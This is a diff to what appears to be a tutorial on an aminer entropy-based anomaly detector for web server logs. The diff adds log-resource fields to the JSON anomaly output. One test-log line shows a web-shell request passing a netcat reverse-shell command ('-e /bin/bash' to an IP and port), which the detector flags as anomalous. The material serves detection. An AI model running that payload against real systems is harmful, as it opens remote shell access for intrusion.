@@ -81,7 +81,8 @@ And we can see that we already get lots of anomalies. Let's have a closer look a
       "/"
     ],
     "CriticalValue": 0.0,
-    "ProbabilityThreshold": 0.15
+    "ProbabilityThreshold": 0.15,
+    "LogResource": "file:////tmp/entropy_train.log"
   },
   "LogData": {
     "RawLogData": [
@@ -109,7 +110,8 @@ And we can see that we already get lots of anomalies. Let's have a closer look a
       "/wp-includes/css/dist/block-library/style.min.css?ver=5.8.1"
     ],
     "CriticalValue": 0.016666666666666666,
-    "ProbabilityThreshold": 0.15
+    "ProbabilityThreshold": 0.15,
+    "LogResource": "file:////tmp/entropy_train.log"
   },
   "LogData": {
     "RawLogData": [
@@ -142,7 +144,8 @@ So, the first anomaly corresponds to the first line in the file, where the reque
       "/wp-cron.php?doing_wp_cron=1633280931.1716330051422119140625"
     ],
     "CriticalValue": 0.1480314621617555,
-    "ProbabilityThreshold": 0.15
+    "ProbabilityThreshold": 0.15,
+    "LogResource": "file:////tmp/entropy_train.log"
   },
   "LogData": {
     "RawLogData": [
@@ -222,7 +225,8 @@ root@user-5:/home/ubuntu/entropy# aminer -c config_test.yml
       "/static/evil.php?cmd=netcat%20-e%20/bin/bash%20192.168.10.238%209951"
     ],
     "CriticalValue": 0.0997565057530329,
-    "ProbabilityThreshold": 0.12
+    "ProbabilityThreshold": 0.12,
+    "LogResource": "file:////tmp/entropy_test.log"
   },
   "LogData": {
     "RawLogData": [
